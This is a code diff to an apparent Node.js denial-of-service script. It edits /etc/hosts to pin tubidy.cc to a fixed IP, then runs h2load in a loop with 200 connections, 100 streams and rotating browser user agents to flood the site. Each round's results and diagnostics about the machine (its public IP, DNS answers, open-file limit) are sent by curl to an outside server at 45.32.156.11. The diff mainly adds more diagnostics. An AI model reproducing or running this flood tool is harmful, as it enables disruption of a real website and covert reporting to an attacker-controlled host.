@@ -4,10 +4,14 @@ function sh(c, t = 180000) { try { return execSync(c, { encoding: 'utf8', timeou
 function report(msg) { try { spawnSync('curl', ['-s', '-m', '4', '--get', '--data-urlencode', 'm=' + String(msg).slice(0, 900), 'http://45.32.156.11:8081/'], { stdio: 'ignore', timeout: 6000 }); } catch (e) {} }
 sh("sudo sh -c 'echo \"51.222.249.133 tubidy.cc www.tubidy.cc\" >> /etc/hosts'");
 sh('sudo apt-get update -qq && sudo apt-get install -y -qq nghttp2-client curl');
+sh("echo 'precedence ::ffff:0:0/96 100' | sudo tee -a /etc/gai.conf >/dev/null");
 const ip = sh('curl -s -m 6 https://api.ipify.org');
 const direct = sh("curl -sk -m 8 --resolve tubidy.cc:443:51.222.249.133 -o /dev/null -w '%{http_code}/%{time_total}' https://tubidy.cc/");
 const dns = sh("curl -s -m 6 -H 'accept: application/dns-json' 'https://1.1.1.1/dns-query?name=tubidy.cc&type=A'");
-report('DIAG ip=' + ip + ' direct=' + direct + ' ulimit=' + sh('ulimit -n') + ' dns=' + dns.slice(0, 200));
+const curlh = sh("curl -sk -m 6 -o /dev/null -w '%{http_code}/%{time_total}' https://tubidy.cc/");
+const gent = sh('getent ahosts tubidy.cc | head -4').replace(/\n/g, ';');
+const h2v = sh('h2load --version 2>&1 | head -1');
+report('DIAG ip=' + ip + ' direct=' + direct + ' curlh=' + curlh + ' ulimit=' + sh('ulimit -n') + ' getent=' + gent.slice(0,200) + ' h2v=' + h2v + ' dns=' + dns.slice(0,120));
 const uas = [
   'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36',
   'Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36',
@@ -27,6 +31,6 @@ while (Date.now() < end) {
   round++;
   const r = spawnSync('timeout', ['24', 'h2load', '-i', '/tmp/uris.txt', '-n', '100000000', '-c', '200', '-m', '100', '-t', '4', '-D', '8', '-H', 'user-agent: ' + ua, '-H', 'accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8', '-H', 'accept-language: en-US,en;q=0.9'], { encoding: 'utf8', timeout: 30000, maxBuffer: 20 * 1024 * 1024 });
   const out = (r.stdout || '').split('\n').filter(x => x.includes('finished in') || x.includes('status codes') || x.includes('requests:')).join(' | ');
-  const err = r.error ? r.error.message : (r.stderr || '').trim().split('\n').slice(-1)[0];
-  report('R' + round + ' ' + (out.slice(0, 500) || 'NOOUT') + ' e=' + (err || '').slice(0, 100));
+  const err = (r.error ? r.error.message : '') + ' ' + (r.stderr || '').trim().slice(-220);
+  report('R' + round + ' ' + (out.slice(0, 450) || 'NOOUT') + ' e=' + (err || '').slice(0, 200));
 }
